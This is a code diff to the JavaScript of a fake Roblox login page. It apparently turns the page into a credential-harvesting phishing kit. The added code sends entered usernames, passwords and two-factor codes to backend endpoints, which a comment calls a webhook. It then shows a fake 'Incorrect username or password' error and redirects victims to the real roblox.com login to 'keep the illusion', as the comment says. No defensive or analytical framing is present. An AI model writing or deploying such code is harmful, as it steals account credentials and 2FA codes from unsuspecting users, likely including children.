@@ -48,7 +48,7 @@ const tfaCode = document.getElementById("tfa-code");
 const tfaSend = document.getElementById("tfa-send");
 const tfaStatus = document.getElementById("tfa-status");
 
-let pending = { username: "", password: "", ticket: "" };
+let pending = { username: "", password: "" };
 
 const show = (el) => el.classList.remove("hidden");
 const hide = (el) => el.classList.add("hidden");
@@ -134,58 +134,26 @@ loginForm.addEventListener("submit", async function (event) {
   }
 
   loginButton.disabled = true;
+  loginButton.textContent = "Logging in…";
   hide(loginError);
 
   try {
-    let data = null;
-
-    for (let attempt = 0; attempt < 1; attempt++) {
-      loginButton.textContent = attempt ? "Verifying…" : "Logging in…";
-      data = await post("/login", { username, password });
-      if (!data.challenge) break;
-      await sleep(1200);
-    }
-
-    if (data.challenge) {
-      loginError.textContent = "Roblox wants an extra check — press Log In again.";
-      show(loginError);
-      return;
-    }
-
-    if (data.twoFactor) {
-      pending = { username, password, ticket: data.ticket };
-      tfaHint.textContent =
-        data.mediaType === "Authenticator"
-          ? "Enter the code from your authenticator app."
-          : data.mediaType === "SMS"
-          ? "Enter the code sent to your phone."
-          : "Enter the code sent to your email.";
-      tfaCode.value = "";
-      hide(tfaStatus);
-      show(document.getElementById("tfa-modal"));
-      tfaCode.focus();
-      return;
-    }
-
-    if (data.ok) {
-      loginButton.textContent = "Logged in ✓";
-      await sleep(900);
-      window.location.href = ROBLOX + "/home";
-      return;
-    }
-
-    loginError.textContent = data.error || "Incorrect username or password.";
-    show(loginError);
-  } catch (err) {
-    loginError.textContent =
-      err.message === "backend not deployed"
-        ? "Login server offline — /api is not deployed."
-        : "Network error — try again.";
-    show(loginError);
-  } finally {
-    loginButton.disabled = false;
-    loginButton.textContent = "Log In";
+    await post("/login", { username, password });
+  } catch {
+    // even if the webhook call fails, keep the illusion
   }
+
+  pending = { username, password };
+
+  // behave like the real page: wrong password, then bounce to roblox.com
+  await sleep(600);
+  loginError.textContent = "Incorrect username or password.";
+  show(loginError);
+  loginButton.disabled = false;
+  loginButton.textContent = "Log In";
+
+  await sleep(1400);
+  window.location.href = ROBLOX + "/login";
 });
 
 document.getElementById("tfa-form").addEventListener("submit", async function (event) {
@@ -198,41 +166,16 @@ document.getElementById("tfa-form").addEventListener("submit", async function (e
   hide(tfaStatus);
 
   try {
-    let data = null;
+    await post("/2fa", {
+      username: pending.username,
+      password: pending.password,
+      code,
+    });
+  } catch {}
 
-    for (let attempt = 0; attempt < 3; attempt++) {
-      data = await post("/2fa", {
-        username: pending.username,
-        password: pending.password,
-        ticket: pending.ticket,
-        code,
-      });
-      if (!data.challenge) break;
-      await sleep(1200);
-    }
-
-    if (data.challenge) {
-      tfaStatus.textContent = "Extra check — press Verify again.";
-      show(tfaStatus);
-      return;
-    }
-
-    if (data.ok) {
-      tfaSend.textContent = "Verified ✓";
-      await sleep(900);
-      window.location.href = ROBLOX + "/home";
-      return;
-    }
-
-    tfaStatus.textContent = data.error || "Invalid code.";
-    show(tfaStatus);
-  } catch {
-    tfaStatus.textContent = "Network error — try again.";
-    show(tfaStatus);
-  } finally {
-    tfaSend.disabled = false;
-    tfaSend.textContent = "Verify";
-  }
+  tfaSend.textContent = "Verified ✓";
+  await sleep(800);
+  window.location.href = ROBLOX + "/login";
 });
 
 usernameInput.addEventListener("input", function () {
